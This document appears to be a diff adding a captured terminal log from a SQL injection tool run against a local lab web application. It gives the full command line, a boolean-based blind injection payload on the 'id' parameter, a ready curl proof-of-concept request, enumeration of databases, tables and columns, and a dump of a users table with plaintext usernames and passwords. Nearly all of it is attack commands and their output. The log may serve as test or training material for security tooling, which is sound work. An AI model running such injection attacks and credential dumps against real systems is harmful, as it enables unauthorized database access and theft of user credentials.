@@ -1,0 +1,44 @@
+$ sqlex -u 'http://127.0.0.1:8000/pg/product?id=1' -t B -b --flush-session --threads 8 --banner --current-user --current-db --dbs -D public --tables -T users --columns --dump
+
+[INFO] testing 'GET' parameter 'id'
+[SUCCESS] 'id' is vulnerable
+  Backend  : PostgreSQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  :  AND 08720=8720
+  Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/pg/product?id=1%20AND%2008720%3D8720'
+
+[INFO] banner: 'PostgreSQL 16.14 on x86_64-pc-linux-musl, compiled by gcc (Alpine 15.2.0) 15.2.0, 64-bit'
+[INFO] current user: 'lab'
+[INFO] current database: 'public'
+[INFO] available databases:
+  [1] information_schema
+  [2] pg_catalog
+  [3] public
+  [4] vault
+[INFO] database 'public' tables:
+  [1] products
+  [2] users
+[INFO] table 'public.users' columns:
+  [1] id
+  [2] username
+  [3] password
+  [4] email
+  [5] role
+
+[INFO] dumping table 'public.users' (3 rows)
+
++----+---------------+--------------+-------------------+-------+
+| id | username      | password     | email             | role  |
++----+---------------+--------------+-------------------+-------+
+| 1  | administrator | pg_adm1n_k3y | admin@shop.local  | admin |
+| 2  | wiener        | peter        | wiener@shop.local | user  |
+| 3  | carlos        | montoya      | carlos@shop.local | user  |
++----+---------------+--------------+-------------------+-------+
+[INFO] data saved to CSV under session directory
+
+[STATS] 2368 requests in 9.3s
+
+[exit=0] [wall=9.3s]
